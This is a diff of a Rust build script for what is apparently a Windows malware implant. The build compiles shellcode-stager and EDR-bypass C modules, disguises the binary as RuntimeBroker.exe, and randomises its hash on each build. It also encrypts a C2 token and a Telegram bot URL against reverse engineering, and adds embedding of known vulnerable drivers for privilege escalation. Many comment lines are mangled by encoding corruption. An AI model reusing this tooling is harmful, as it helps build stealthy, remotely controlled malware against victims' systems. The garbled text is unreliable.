@@ -6,10 +6,10 @@ fn main() {
     let target = std::env::var("TARGET").unwrap_or_default();
     
     if target.contains("windows") {
-        // ═══════════════════════════════════════════════════════════════
+        // ΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉ
         // 1. Compile all native C modules into a single static library
-        //    Pure C — no g++ dependency required for cross-compilation.
-        // ═══════════════════════════════════════════════════════════════
+        //    Pure C ΓÇö no g++ dependency required for cross-compilation.
+        // ΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉ
         cc::Build::new()
             .file("src/native/c/ghoststack.c")
             .file("src/native/c/hwbp_bypass.c")
@@ -57,10 +57,10 @@ fn main() {
         }
 
         
-        // ═══════════════════════════════════════════════════════════════
+        // ΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉ
         // 2. PE Resource Spoofing (version info)
         // Makes binary look like legitimate Windows software
-        // ═══════════════════════════════════════════════════════════════
+        // ΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉ
         let mut res = winres::WindowsResource::new();
         res.set("OriginalFilename", "RuntimeBroker.exe");
         res.set("FileDescription", "Runtime Broker");
@@ -74,15 +74,15 @@ fn main() {
         let _ = res.compile();
     }
     
-    // ═══════════════════════════════════════════════════════════════
+    // ΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉ
     // 3. Generate random padding (changes binary hash every build)
-    // ═══════════════════════════════════════════════════════════════
+    // ΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉ
     generate_padding();
     
-    // ═══════════════════════════════════════════════════════════════
+    // ΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉ
     // 4. Encrypt secrets from secrets.conf into const byte arrays
     //    Plaintext tokens NEVER appear in the binary.
-    // ═══════════════════════════════════════════════════════════════
+    // ΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉ
     encrypt_secrets();
     
     println!("cargo:rerun-if-changed=build.rs");
@@ -102,6 +102,28 @@ fn main() {
     println!("cargo:rerun-if-changed=src/native/c/pe_header_stomper.c");
     println!("cargo:rerun-if-changed=src/native/c/bof_crash_guard.c");
     println!("cargo:rerun-if-changed=src/native/c/shellcode_stager.c");
+
+    // ── Driver payload embedding (src/privesc/driver/) ──────────────────
+    // Drop .sys files here → they get compiled into the binary automatically.
+    // cfg flags enable conditional include_bytes!() in embedded_drivers.rs.
+    let driver_dir = std::path::PathBuf::from(
+        std::env::var("CARGO_MANIFEST_DIR").unwrap_or_default()
+    ).join("src").join("privesc").join("driver");
+
+    for (filename, cfg_flag) in &[
+        ("rtcore64.sys",   "has_rtcore64_payload"),
+        ("warsaw_pm.sys",  "has_warsaw_payload"),
+        ("dbutil_2_3.sys", "has_dbutil_payload"),
+        ("ztldrv.sys",     "has_ztldrv_payload"),
+        ("vulndriver.sys", "has_vulndriver_payload"),
+    ] {
+        let path = driver_dir.join(filename);
+        if path.exists() {
+            println!("cargo:rustc-cfg={}", cfg_flag);
+            println!("cargo:rerun-if-changed={}", path.display());
+        }
+    }
+    println!("cargo:rerun-if-changed={}", driver_dir.display());
 }
 
 /// Generate random padding data that gets embedded in the binary.
@@ -121,27 +143,27 @@ fn generate_padding() {
     fs::write(&path, &padding).expect("Failed to write padding");
 }
 
-// ═══════════════════════════════════════════════════════════════════════════
+// ΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉ
 // COMPILE-TIME SECRET ENCRYPTION
 //
 // Architecture:
 //   secrets.conf (plaintext, gitignored, developer-only)
-//       ↓  build.rs reads at compile time
-//   derive_key(SALT, field_name) → unique XOR keystream per field
-//       ↓  XOR encrypt each value
+//       Γåô  build.rs reads at compile time
+//   derive_key(SALT, field_name) ΓåÆ unique XOR keystream per field
+//       Γåô  XOR encrypt each value
 //   $OUT_DIR/secrets_gen.rs (const byte arrays, never on disk as plaintext)
-//       ↓  include!() in config.rs
+//       Γåô  include!() in config.rs
 //   Runtime decryption with identical derive_key()
 //
 // Anti-reverse-engineering properties:
 //   1. Plaintext NEVER appears as string literals in the binary
 //   2. Each field uses a DIFFERENT keystream (can't XOR-crib between fields)
 //   3. The salt is in build.rs which is NOT shipped with the binary
-//   4. build.rs is the developer's source — if they have that, they
+//   4. build.rs is the developer's source ΓÇö if they have that, they
 //      already have secrets.conf, so no information is lost
-// ═══════════════════════════════════════════════════════════════════════════
+// ΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉΓòÉ
 
-/// 32-byte salt — looks like random noise to a reverse engineer.
+/// 32-byte salt ΓÇö looks like random noise to a reverse engineer.
 /// This constant lives ONLY in build.rs (not shipped in the binary).
 /// The same salt MUST be duplicated in config.rs for decryption.
 const SALT: [u8; 32] = [
@@ -153,9 +175,9 @@ const SALT: [u8; 32] = [
 
 /// Derive a deterministic keystream from salt + field name.
 /// Uses FNV-1a to seed a splitmix64 PRNG for the keystream.
-/// No external crates needed — pure arithmetic.
+/// No external crates needed ΓÇö pure arithmetic.
 fn derive_key(salt: &[u8], field: &[u8], length: usize) -> Vec<u8> {
-    // FNV-1a hash of salt + field → 64-bit seed
+    // FNV-1a hash of salt + field ΓåÆ 64-bit seed
     let mut state: u64 = 0xcbf29ce484222325; // FNV offset basis
     for &b in salt.iter().chain(field.iter()) {
         state ^= b as u64;
@@ -217,8 +239,8 @@ fn encrypt_secrets() {
             }
         }
     } else {
-        // No secrets.conf — emit empty placeholders so it still compiles
-        eprintln!("cargo:warning=secrets.conf not found — using empty placeholders");
+        // No secrets.conf ΓÇö emit empty placeholders so it still compiles
+        eprintln!("cargo:warning=secrets.conf not found ΓÇö using empty placeholders");
     }
     
     let get = |key: &str| -> String {
@@ -233,7 +255,7 @@ fn encrypt_secrets() {
     let enc_na = encrypt_field(get("na").as_bytes(), "na");
     let enc_c2_token = encrypt_field(get("c2_token").as_bytes(), "c2_token");
     
-    // Telegram URL parts — pre-split and individually encrypted
+    // Telegram URL parts ΓÇö pre-split and individually encrypted
     let url_parts = ["https://", "api.", "telegram.", "org/", "bot"];
     let mut url_consts = Vec::new();
     for (i, part) in url_parts.iter().enumerate() {
@@ -247,7 +269,7 @@ fn encrypt_secrets() {
     
     // Generate the Rust source file
     let generated = format!(
-        r#"// AUTO-GENERATED by build.rs — DO NOT EDIT
+        r#"// AUTO-GENERATED by build.rs ΓÇö DO NOT EDIT
 // Encrypted secrets from secrets.conf
 // Plaintext values do NOT exist anywhere in this binary.
 
